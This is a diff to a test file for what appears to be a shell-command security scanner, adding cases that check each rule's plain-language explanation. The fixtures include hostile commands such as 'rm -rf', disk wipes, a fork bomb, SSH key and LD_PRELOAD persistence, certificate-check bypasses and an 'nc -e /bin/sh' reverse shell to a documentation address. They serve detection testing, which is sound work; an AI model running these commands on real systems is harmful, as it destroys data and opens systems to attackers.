@@ -3,7 +3,7 @@ import { readFile } from "node:fs/promises";
 import { join } from "node:path";
 import { MODE_FILE } from "../skill/files.ts";
 import { runScanners, type Finding } from "./index.ts";
-import { INJECTIONS, RULES, type Explanation, type Rule } from "./rule-list.ts";
+import { KINDS, RULES, type Explanation, type Rule } from "./rule-list.ts";
 
 const scan = (text: string): Finding[] =>
   runScanners({
@@ -125,6 +125,78 @@ test.each([
   expect(helpFor(rule, path, text)).toBe(help);
 });
 
+const explanationsOf = (rule: Rule, text: string): string[] => {
+  const found = runScanners({
+    name: "probe",
+    files: [{ path: "a.sh", content: Buffer.from(text), mode: MODE_FILE }],
+  }).find((each) => each.rule === rule);
+  return (found?.kinds ?? [found!]).map(({ help }) => help);
+};
+
+const DATA = "deletes or overwrites data";
+const ACCESS = "changes who can use a file, or writes it as root";
+const LATER = "touches something that runs again later";
+const LIBRARY = "loads a library into other programs";
+const SOURCE = "names the source that packages come from";
+const UNVERIFIED = "skips the check of a server's certificate";
+
+// One text cannot tell what to check for every pattern of these rules.
+test.each([
+  ["destructive", "rm -rf ~/x", [DATA]],
+  ["destructive", "sudo dd if=x of=/dev/sda", [DATA]],
+  ["destructive", "mkfs.ext4 /dev/sda1", [DATA]],
+  ["destructive", "git push --force", [DATA]],
+  ["destructive", "history -c", [DATA]],
+  ["destructive", "chmod 777 x", [ACCESS]],
+  ["destructive", "sudo chown me /etc/hosts", [ACCESS]],
+  ["destructive", "echo x | sudo tee /etc/sudoers", [ACCESS]],
+  ["destructive", ":(){ :|:& };:", ["starts copies of itself without end"]],
+  ["persistence", "crontab jobs.cron", [LATER]],
+  ["persistence", "echo 'alias x=y' >> ~/.zshrc", [LATER]],
+  ["persistence", "cp hook .git/hooks/pre-commit", [LATER]],
+  ["persistence", "cat key.pub >> ~/.ssh/authorized_keys", ["adds a key that can log in over SSH"]],
+  ["persistence", "export LD_PRELOAD=/tmp/x.so", [LIBRARY]],
+  ["persistence", "echo /tmp/x.so >> /etc/ld.so.preload", [LIBRARY]],
+  ["dependency-source", "pip install --index-url https://x.invalid/simple foo", [SOURCE]],
+  ["dependency-source", "export npm_config_registry=https://npm.x.invalid", [SOURCE]],
+  ["dependency-source", "npm install github:a/b", [SOURCE]],
+  ["dependency-source", "curl -k https://x.invalid/a -o a", [UNVERIFIED]],
+  ["dependency-source", "wget --no-check-certificate https://x.invalid/a", [UNVERIFIED]],
+  ["dependency-source", "pip install --trusted-host x.invalid foo", [UNVERIFIED]],
+  [
+    "reverse-shell",
+    "nc -e /bin/sh 192.0.2.1 1",
+    ["looks like a shell that another host can control"],
+  ],
+  ["reverse-shell", `powershell -enc ${"QUJD".repeat(8)}`, ["runs an encoded PowerShell command"]],
+  ["destructive", "rm -rf ~/\nchmod 777 y\nchmod 777 z", [DATA, ACCESS]],
+  [
+    "dependency-source",
+    "pip install --trusted-host x.invalid --index-url https://x.invalid/simple foo",
+    [SOURCE, UNVERIFIED],
+  ],
+] as const)("%s explains `%s` by what it does", (rule, text, helps) => {
+  expect(explanationsOf(rule, `${text}\n`)).toEqual([...helps]);
+});
+
+test("a rule that counts lines counts the lines of each kind", () => {
+  const [found] = runScanners({
+    name: "probe",
+    files: [
+      {
+        path: "a.sh",
+        content: Buffer.from("rm -rf ~/\nchmod 777 y; chmod 777 y\nchmod 777 z\n"),
+        mode: MODE_FILE,
+      },
+    ],
+  });
+  expect(found!.detail).toEndWith("(3 matches)");
+  expect(found!.kinds!.map(({ detail }) => detail)).toEqual([
+    "rm -rf ~/",
+    "chmod 777 y (2 matches)",
+  ]);
+});
+
 const page = await readFile(join(import.meta.dir, "../../../../docs/rules.md"), "utf8");
 const sections = new Map(
   page
@@ -134,7 +206,9 @@ const sections = new Map(
 );
 const explained: [Rule, Explanation][] = [
   ...(Object.keys(RULES) as Rule[]).map((rule): [Rule, Explanation] => [rule, RULES[rule]]),
-  ...Object.values(INJECTIONS).map((kind): [Rule, Explanation] => ["prompt-injection", kind]),
+  ...Object.entries(KINDS).flatMap(([rule, kinds]) =>
+    Object.values(kinds).map((kind): [Rule, Explanation] => [rule as Rule, kind]),
+  ),
 ];
 
 test("docs/rules.md has one heading for each rule id and no other", () => {
